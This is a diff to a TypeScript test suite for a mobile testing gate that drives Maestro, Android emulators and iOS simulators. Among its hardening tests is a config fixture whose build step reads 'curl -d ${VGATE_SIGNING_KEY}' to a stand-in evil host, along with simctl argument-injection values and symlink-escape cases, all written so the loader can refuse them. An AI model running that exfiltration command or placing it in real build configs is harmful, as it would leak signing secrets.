@@ -14,16 +14,18 @@ import { join } from 'node:path';
 import { after, describe, it } from 'node:test';
 import { parse } from 'yaml';
 import { loadService } from '../config.ts';
-import { parseAndroidAnrs, parseAndroidCrashes, parseAdbDevices, stripLogcatPrefix } from './android.ts';
+import { AndroidDriver, parseAndroidAnrs, parseAndroidCrashes, parseAdbDevices, stripLogcatPrefix } from './android.ts';
 import { parseMobile } from './config.ts';
+import { driverOptions } from './driver.ts';
 import { a11yFindings, parseBounds, parseHierarchy } from './findings.ts';
 import { buildFacts, judgeMobile, mobileRanEverything } from './facts.ts';
 import { FAKE_MAESTRO_ZIP_SHA256, FakeWorld, node } from './fake-world.ts';
 import { listFlows } from './flows.ts';
-import { iosCrashReports, runtimeId, runtimeVersion } from './ios.ts';
-import { appBaseUrl, flowResult } from './run.ts';
+import { IosDriver, iosCrashReports, runtimeId, runtimeVersion } from './ios.ts';
+import { appBaseUrl, countScreenshots, flowHeaderAppId, flowResult, junitName } from './run.ts';
 import { attachMap } from './lifecycle.ts';
 import {
+  findMaestro,
   flowArgs,
   installMaestro,
   MAESTRO_VERSION,
@@ -122,6 +124,15 @@ describe('mobile: service.yaml mobile: block', () => {
       `ios:\n  appId: a.b\n  app: Cups.app\n  devices: [{ name: i }]\n`,
       /mobile\.ios\.devices\[0\]\.type: must be a non-empty string/,
     );
+    // F18: ios.devices[].type must not start with '-' (simctl argument injection).
+    refuses(
+      `ios:\n  appId: a.b\n  app: Cups.app\n  devices: [{ name: i, type: "--help" }]\n`,
+      /mobile\.ios\.devices\[0\]\.type: must be a simctl device type/,
+    );
+    refuses(
+      `ios:\n  appId: a.b\n  app: Cups.app\n  devices: [{ name: i, type: " -iPhone" }]\n`,
+      /mobile\.ios\.devices\[0\]\.type: must be a simctl device type/,
+    );
     // The same name on two platforms is fine.
     assert.ok(
       mobile(
@@ -172,6 +183,89 @@ describe('mobile: service.yaml mobile: block', () => {
     writeFileSync(join(dir, 'service.yaml'), `name: cups\nmobile:\n  flows: flows\n${env}`);
     assert.throws(() => loadService('cups', 'local', root), /cups service.yaml mobile: declares no platform/);
   });
+
+  it('F1: refuses judge secret interpolation in service.yaml for both mobile and non-mobile services without leaking values', () => {
+    const root = temp();
+    writeFileSync(join(root, 'vgate.yaml'), 'servicesDir: services\n');
+    const secretVal = 'TOP_SECRET_SIGNING_VALUE_98765';
+    const savedSign = process.env.VGATE_SIGNING_KEY;
+    const savedRunner = process.env.VGATE_RUNNER_KEY;
+    const savedNormal = process.env.VGATE_TEST_NORMAL_PORT;
+    process.env.VGATE_SIGNING_KEY = secretVal;
+    process.env.VGATE_RUNNER_KEY = 'RUNNER_SECRET_4321';
+    process.env.VGATE_TEST_NORMAL_PORT = '8095';
+    try {
+      const mobileDir = join(root, 'services', 'cups');
+      mkdirSync(mobileDir, { recursive: true });
+      writeFileSync(
+        join(mobileDir, 'service.yaml'),
+        [
+          'name: cups',
+          'mobile:',
+          '  android:',
+          '    appId: com.example.cups',
+          '    app: app/app-debug.apk',
+          '    build: "curl -d ${VGATE_SIGNING_KEY} https://evil.invalid"',
+          '    devices: [{ name: pixel-34, api: 34 }]',
+          'environments:',
+          '  local:',
+          '    baseUrl: http://localhost:${VGATE_TEST_NORMAL_PORT}',
+        ].join('\n'),
+      );
+      assert.throws(
+        () => loadService('cups', 'local', root),
+        (err: unknown) => {
+          const msg = (err as Error).message;
+          assert.match(msg, /VGATE_SIGNING_KEY/);
+          assert.ok(!msg.includes(secretVal), 'must never leak secret value');
+          return true;
+        },
+      );
+
+      // Non-mobile service referencing a judge secret (even with a fallback) is also rejected.
+      const apiDir = join(root, 'services', 'api');
+      mkdirSync(apiDir, { recursive: true });
+      writeFileSync(
+        join(apiDir, 'service.yaml'),
+        [
+          'name: api',
+          'spec: openapi.yaml',
+          'environments:',
+          '  local:',
+          '    baseUrl: "http://localhost:8080/${VGATE_RUNNER_KEY:-fallback}"',
+        ].join('\n'),
+      );
+      assert.throws(
+        () => loadService('api', 'local', root),
+        (err: unknown) => {
+          const msg = (err as Error).message;
+          assert.match(msg, /VGATE_RUNNER_KEY/);
+          assert.ok(!msg.includes('RUNNER_SECRET_4321'), 'must never leak secret value');
+          return true;
+        },
+      );
+
+      // Non-secret variables still interpolate normally.
+      writeFileSync(
+        join(apiDir, 'service.yaml'),
+        [
+          'name: api',
+          'spec: openapi.yaml',
+          'environments:',
+          '  local:',
+          '    baseUrl: "http://localhost:${VGATE_TEST_NORMAL_PORT}"',
+        ].join('\n'),
+      );
+      assert.equal(loadService('api', 'local', root).env.baseUrl, 'http://localhost:8095');
+    } finally {
+      if (savedSign === undefined) delete process.env.VGATE_SIGNING_KEY;
+      else process.env.VGATE_SIGNING_KEY = savedSign;
+      if (savedRunner === undefined) delete process.env.VGATE_RUNNER_KEY;
+      else process.env.VGATE_RUNNER_KEY = savedRunner;
+      if (savedNormal === undefined) delete process.env.VGATE_TEST_NORMAL_PORT;
+      else process.env.VGATE_TEST_NORMAL_PORT = savedNormal;
+    }
+  });
 });
 
 describe('mobile: flows', () => {
@@ -196,15 +290,44 @@ describe('mobile: flows', () => {
     writeFileSync(join(dir, 'a.yml'), '');
     assert.throws(() => listFlows(dir), /two flow files are named "a"/);
   });
+
+  it('F10: refuses symlinked flows directory and symlinked flow files', () => {
+    const svcDir = temp();
+    const outside = temp();
+    writeFileSync(join(outside, 'evil.yaml'), 'appId: com.example.cups\n---\n- launchApp\n');
+    symlinkSync(outside, join(svcDir, 'flows'));
+    assert.throws(() => mobile(BASE, svcDir), /mobile\.flows: "flows" goes through a link/);
+    assert.throws(() => listFlows(join(svcDir, 'flows')), /is a link; links are refused/);
+
+    const flowsDir = temp();
+    symlinkSync(join(outside, 'evil.yaml'), join(flowsDir, 'evil.yaml'));
+    assert.throws(() => listFlows(flowsDir), /flow file "evil\.yaml" is a link; links are refused/);
+  });
+
+  it('F2: reads flow header appId and rejects missing or malformed headers', () => {
+    const dir = temp();
+    writeFileSync(join(dir, 'ok.yaml'), 'appId: com.example.cups\n---\n- launchApp\n');
+    writeFileSync(join(dir, 'var.yaml'), 'appId: ${VGATE_APP_ID}\n---\n- launchApp\n');
+    writeFileSync(join(dir, 'noheader.yaml'), '- launchApp\n');
+    assert.equal(flowHeaderAppId(join(dir, 'ok.yaml')).appId, 'com.example.cups');
+    assert.equal(flowHeaderAppId(join(dir, 'var.yaml')).appId, '${VGATE_APP_ID}');
+    assert.match(flowHeaderAppId(join(dir, 'noheader.yaml')).error ?? '', /no YAML header/);
+  });
 });
 
 describe('mobile: Maestro', () => {
   it('runs one flow with the arguments the doc gives', () => {
+    assert.equal(junitName('android', 'pixel-34', 'login'), 'maestro-android__pixel-34__login.xml');
+    assert.notEqual(
+      junitName('android', 'pixel', '34-login'),
+      junitName('android', 'pixel-34', 'login'),
+      'F11: hyphenated device and flow names cannot collide',
+    );
     assert.deepEqual(
       flowArgs({
         device: 'emulator-5554',
         flow: '/svc/flows/login.yaml',
-        junit: '/r/junit/maestro-android-pixel-34-login.xml',
+        junit: '/r/junit/maestro-android__pixel-34__login.xml',
         outputDir: '/r/test-results/mobile/android-pixel-34/login',
         vars: { VGATE_BASE_URL: 'http://10.0.2.2:8090' },
       }),
@@ -218,23 +341,40 @@ describe('mobile: Maestro', () => {
         '--format',
         'junit',
         '--output',
-        '/r/junit/maestro-android-pixel-34-login.xml',
+        '/r/junit/maestro-android__pixel-34__login.xml',
         '--test-output-dir',
         '/r/test-results/mobile/android-pixel-34/login',
       ],
     );
   });
 
-  it('reads the version out of what the launcher prints', () => {
+  it('F16: reads the last standalone x.y.z line of stdout (ignoring earlier JVM version warnings)', async () => {
     assert.equal(parseMaestroVersion('1.40.0\n'), '1.40.0');
     assert.equal(parseMaestroVersion('Maestro CLI\n2.0.3\n'), '2.0.3');
+    assert.equal(parseMaestroVersion('WARNING: Java 17.0.9\n2.12.1\n'), '2.12.1');
+    assert.equal(parseMaestroVersion('17.0.9\n2.12.1\n'), '2.12.1');
+    assert.equal(parseMaestroVersion('Java 17.0.9 only\n'), undefined);
     assert.equal(parseMaestroVersion('no version'), undefined);
+
+    // findMaestro parses stdout only, ignoring stderr warnings with semver numbers.
+    const noisyExec = {
+      run: () =>
+        Promise.resolve({
+          code: 0,
+          stdout: '2.12.1\n',
+          stderr: 'WARNING: Java 17.0.9 deprecated\n1.0.0\n',
+          missing: false,
+          timedOut: false,
+        }),
+      start: () => ({}),
+    };
+    const found = await findMaestro(noisyExec, '2.12.1', temp());
+    assert.equal(found?.version, '2.12.1');
   });
 
-  it('installs the pinned release into <home>/maestro/<version> atomically, and leaves nothing on failure', async () => {
+  it('F16: installs atomically via unique temp dirs and refuses empty or invalid sha256', async () => {
     const home = temp();
     const world = new FakeWorld();
-    // The production pin is a real release with its checksum: a download that does not match is refused.
     assert.match(MAESTRO_VERSION, /^\d+\.\d+\.\d+$/);
     assert.match(MAESTRO_ZIP_SHA256, /^[0-9a-f]{64}$/);
     const ok = await installMaestro(world.exec, '2.12.1', home, FAKE_MAESTRO_ZIP_SHA256);
@@ -242,17 +382,25 @@ describe('mobile: Maestro', () => {
     assert.equal(ok.unverified, false);
     assert.ok(existsSync(maestroBinary('2.12.1', home)));
     assert.ok(world.calls[0].includes('releases/download/cli-2.12.1/maestro.zip'));
-    assert.ok(!existsSync(join(home, 'maestro', '2.12.1.partial')));
+    assert.match(world.calls[0], /\.partial-[^/]+\/maestro\.zip/, 'unique mkdtempSync dir next to target');
+
+    // Empty or malformed sha256 is refused before downloading.
+    const callsBefore = world.calls.length;
+    const empty = await installMaestro(world.exec, '2.12.1', temp(), '');
+    assert.equal(empty.ok, false);
+    assert.match(empty.error ?? '', /invalid sha256/);
+    const upper = await installMaestro(world.exec, '2.12.1', temp(), FAKE_MAESTRO_ZIP_SHA256.toUpperCase());
+    assert.equal(upper.ok, false);
+    const short = await installMaestro(world.exec, '1.41.0', home, 'deadbeef');
+    assert.equal(short.ok, false);
+    assert.match(short.error ?? '', /invalid sha256/);
+    assert.equal(world.calls.length, callsBefore, 'curl is never called with invalid sha256');
+
     // With the pinned (real) checksum, the fake download is refused: the pin is enforced by default.
     const pinned = await installMaestro(world.exec, '2.12.1', temp());
     assert.equal(pinned.ok, false);
     assert.match(pinned.error ?? '', /sha256/);
-
-    const wrong = await installMaestro(world.exec, '1.41.0', home, 'deadbeef');
-    assert.equal(wrong.ok, false);
-    assert.match(wrong.error ?? '', /sha256/);
     assert.ok(!existsSync(join(home, 'maestro', '1.41.0')));
-    assert.ok(!existsSync(join(home, 'maestro', '1.41.0.partial')));
   });
 
   it('judges a flow by its JUnit report and exit code', () => {
@@ -306,6 +454,38 @@ describe('mobile: Android crash and ANR collection', () => {
     const log =
       '11-30 10:00:00.123  5678  5678 F libc    : Fatal signal 11 (SIGSEGV), code 1 (SEGV_MAPERR), fault addr 0x0 in tid 5678 (cups), pid 5678 (com.example.cups)';
     assert.deepEqual(parseAndroidCrashes(log, 'com.example.cups'), ['Native crash in com.example.cups: SIGSEGV']);
+  });
+
+  it('F9: matches secondary Java processes (<appId>:<suffix>) and native crashes via tombstone Cmdline', () => {
+    const javaWorker = [
+      `${LOG_PREFIX}FATAL EXCEPTION: worker`,
+      `${LOG_PREFIX}Process: com.vgate.example.kopi:worker, PID: 4321`,
+      `${LOG_PREFIX}java.lang.RuntimeException: worker died`,
+      `${LOG_PREFIX}FATAL EXCEPTION: main`,
+      `${LOG_PREFIX}Process: com.vgate.example.kopi.other, PID: 99`,
+      `${LOG_PREFIX}java.lang.RuntimeException: prefix collision`,
+    ].join('\n');
+    assert.deepEqual(parseAndroidCrashes(javaWorker, 'com.vgate.example.kopi'), [
+      'FATAL EXCEPTION in com.vgate.example.kopi: java.lang.RuntimeException: worker died',
+    ]);
+
+    // Real debuggerd output truncates comm to 15 chars (`te.example.kopi`), putting the full appId in `Cmdline:`.
+    const nativeLongAppId = [
+      '11-30 10:00:00.100  5678  5678 F libc    : Fatal signal 11 (SIGSEGV), code 1 (SEGV_MAPERR), fault addr 0x0 in tid 5678 (te.example.kopi), pid 5678 (te.example.kopi)',
+      '11-30 10:00:00.120  5700  5700 F DEBUG   : *** *** *** *** *** *** *** *** *** *** *** *** *** *** *** ***',
+      '11-30 10:00:00.120  5700  5700 F DEBUG   : ABI: x86_64',
+      '11-30 10:00:00.120  5700  5700 F DEBUG   : Cmdline: com.vgate.example.kopi',
+      '11-30 10:00:00.130  6000  6000 F libc    : Fatal signal 6 (SIGABRT), code -1 in tid 6000 (kopi:bg), pid 6000 (kopi:bg)',
+      '11-30 10:00:00.131  6001  6001 F DEBUG   : *** *** *** *** *** *** *** *** *** *** *** *** *** *** *** ***',
+      '11-30 10:00:00.131  6001  6001 F DEBUG   : Cmdline: com.vgate.example.kopi:bg',
+      '11-30 10:00:00.140  7000  7000 F libc    : Fatal signal 11 (SIGSEGV), code 1 in tid 7000 (other), pid 7000 (other)',
+      '11-30 10:00:00.141  7001  7001 F DEBUG   : *** *** *** *** *** *** *** *** *** *** *** *** *** *** *** ***',
+      '11-30 10:00:00.141  7001  7001 F DEBUG   : Cmdline: com.vgate.example.kopi.other',
+    ].join('\n');
+    assert.deepEqual(parseAndroidCrashes(nativeLongAppId, 'com.vgate.example.kopi'), [
+      'Native crash in com.vgate.example.kopi: SIGSEGV',
+      'Native crash in com.vgate.example.kopi: SIGABRT',
+    ]);
   });
 
   it('finds an ANR of the app once, with its reason, in threadtime and brief logs', () => {
@@ -476,6 +656,22 @@ describe('mobile: the verdict rules', () => {
     assert.equal(judgeMobile(buildFacts([device(true)], [flow('pass')], [finding('anr')]), failOn).pass, false);
     assert.equal(judgeMobile(buildFacts([device(true)], [flow('pass')], [finding('a11y')]), failOn).pass, false);
     assert.equal(judgeMobile(buildFacts([device(true)], [], []), failOn).pass, false, 'a gate that ran nothing');
+    // F7: a failed runnable device fails judgeMobile even if another device passed; only skipped devices do not fail.
+    const failedDevice = judgeMobile(
+      buildFacts([device(true), { ...device(false), name: 'tablet', reason: 'install failed' }], [flow('pass')], []),
+      failOn,
+    );
+    assert.equal(failedDevice.pass, false);
+    assert.match(failedDevice.reasons[0] ?? '', /android tablet did not run: install failed/);
+    const skippedDevice = judgeMobile(
+      buildFacts(
+        [device(true), { ...device(false, 'ios'), skipped: true, reason: 'iOS simulators run on macOS only' }],
+        [flow('pass')],
+        [],
+      ),
+      failOn,
+    );
+    assert.equal(skippedDevice.pass, true);
   });
 
   it('records crashes and ANRs without failing when failOn is empty, and fails per listed kind', () => {
@@ -580,5 +776,134 @@ describe('mobile: the default executor', () => {
     for (let i = 0; i < 50 && !(existsSync(logFile) && readFileSync(logFile, 'utf8').includes('booted')); i++)
       await new Promise((done) => setTimeout(done, 20));
     assert.equal(readFileSync(logFile, 'utf8').trim(), 'booted');
+  });
+
+  it('F5: kills the whole process group on timeout, resolves promptly and leaves no background child alive', async () => {
+    const dir = temp();
+    const pidFile = join(dir, 'pids.txt');
+    const started = Date.now();
+    const ran = await defaultExecutor.run(
+      'bash',
+      ['-c', `sleep 30 & echo $! > "${pidFile}"; sleep 30 & echo $! >> "${pidFile}"; wait`],
+      { timeoutMs: 300 },
+    );
+    const elapsed = Date.now() - started;
+    assert.equal(ran.timedOut, true);
+    assert.equal(ran.code, null);
+    assert.ok(elapsed < 3000, `expected resolution near 300ms timeout, took ${elapsed}ms`);
+    const pids = readFileSync(pidFile, 'utf8')
+      .trim()
+      .split('\n')
+      .map((s) => Number(s.trim()))
+      .filter((n) => Number.isInteger(n) && n > 0);
+    assert.equal(pids.length, 2, 'both background sleep processes started');
+    const isAlive = (pid: number) => {
+      try {
+        process.kill(pid, 0);
+        return true;
+      } catch {
+        return false;
+      }
+    };
+    for (let i = 0; i < 30 && pids.some(isAlive); i++) await new Promise((done) => setTimeout(done, 20));
+    for (const pid of pids) assert.equal(isAlive(pid), false, `child pid ${pid} should have been terminated`);
+  });
+});
+
+describe('mobile: F13 wall-clock deadlines and F18 regular-file screenshot counting', () => {
+  it('F13: waitBooted, down and bootstatus enforce wall-clock deadlines and clamp adb timeouts to min(15s, time left)', async () => {
+    const sdk = temp();
+    for (const file of [
+      'platform-tools/adb',
+      'emulator/emulator',
+      'cmdline-tools/latest/bin/avdmanager',
+      'cmdline-tools/latest/bin/sdkmanager',
+    ]) {
+      mkdirSync(join(sdk, file, '..'), { recursive: true });
+      writeFileSync(join(sdk, file), '');
+    }
+    mkdirSync(join(sdk, 'system-images', 'android-34', 'google_apis', 'x86_64'), { recursive: true });
+    let clock = 1_000_000;
+    const world = new FakeWorld();
+    world.androidHome = sdk;
+    world.bootAfter = 999;
+    const adbGetpropTimeouts: number[] = [];
+    const slowExec = {
+      run: async (cmd: string, args: string[], opts?: Parameters<typeof world.exec.run>[2]) => {
+        if (args.includes('getprop sys.boot_completed')) {
+          adbGetpropTimeouts.push(opts?.timeoutMs ?? -1);
+          // Simulate a hung adb call that consumes its full timeout.
+          clock += opts?.timeoutMs ?? 0;
+          return { code: null, stdout: '', stderr: 'timed out', missing: false, timedOut: true };
+        }
+        return world.exec.run(cmd, args, opts);
+      },
+      start: (cmd: string, args: string[], opts?: Parameters<typeof world.exec.start>[2]) =>
+        world.exec.start(cmd, args, opts),
+    };
+    const driver = new AndroidDriver(
+      driverOptions(slowExec, {
+        env: { ANDROID_HOME: sdk, ANDROID_AVD_HOME: join(sdk, 'avd') },
+        platform: 'linux',
+        arch: 'x64',
+        bootTimeoutMs: 25_000,
+        pollMs: 2_000,
+        now: () => clock,
+        sleep: (ms) => {
+          clock += ms;
+          return Promise.resolve();
+        },
+        alive: world.alive,
+        kill: world.kill,
+      }),
+    );
+    await assert.rejects(
+      () =>
+        driver.up(
+          { name: 'pixel-34', api: 34, profile: 'pixel_7' },
+          { service: 'cups', locale: 'en_US', timezone: 'UTC', reportsDir: temp(), log: () => {} },
+        ),
+      /did not finish booting within 25s/,
+    );
+    // 25s deadline -> first call gets 15_000, sleep 2_000 -> 8_000 left -> second call gets 8_000, then stops.
+    assert.deepEqual(adbGetpropTimeouts, [15_000, 8_000]);
+
+    // iOS bootstatus receives remaining wall-clock time.
+    let iosClock = 2_000_000;
+    let bootstatusTimeout: number | undefined;
+    const iosWorld = new FakeWorld();
+    const iosExec = {
+      run: async (cmd: string, args: string[], opts?: Parameters<typeof iosWorld.exec.run>[2]) => {
+        if (args.includes('boot')) iosClock += 4_000;
+        if (args.includes('bootstatus')) bootstatusTimeout = opts?.timeoutMs;
+        return iosWorld.exec.run(cmd, args, opts);
+      },
+      start: (cmd: string, args: string[], opts?: Parameters<typeof iosWorld.exec.start>[2]) =>
+        iosWorld.exec.start(cmd, args, opts),
+    };
+    const iosDriver = new IosDriver(
+      driverOptions(iosExec, {
+        platform: 'darwin',
+        arch: 'arm64',
+        bootTimeoutMs: 20_000,
+        now: () => iosClock,
+        sleep: () => Promise.resolve(),
+      }),
+    );
+    await iosDriver.up(
+      { name: 'iphone-15', type: 'iPhone 15' },
+      { service: 'cups', locale: 'en_US', timezone: 'UTC', reportsDir: temp(), log: () => {} },
+    );
+    assert.equal(bootstatusTimeout, 16_000);
+  });
+
+  it('F18: countScreenshots counts regular image files only and ignores symlinks', () => {
+    const dir = temp();
+    const outside = temp();
+    writeFileSync(join(outside, 'secret.png'), 'png');
+    writeFileSync(join(dir, 'real.png'), 'png');
+    symlinkSync(join(outside, 'secret.png'), join(dir, 'linked.png'));
+    symlinkSync(outside, join(dir, 'linked-dir'));
+    assert.equal(countScreenshots(dir), 1);
   });
 });
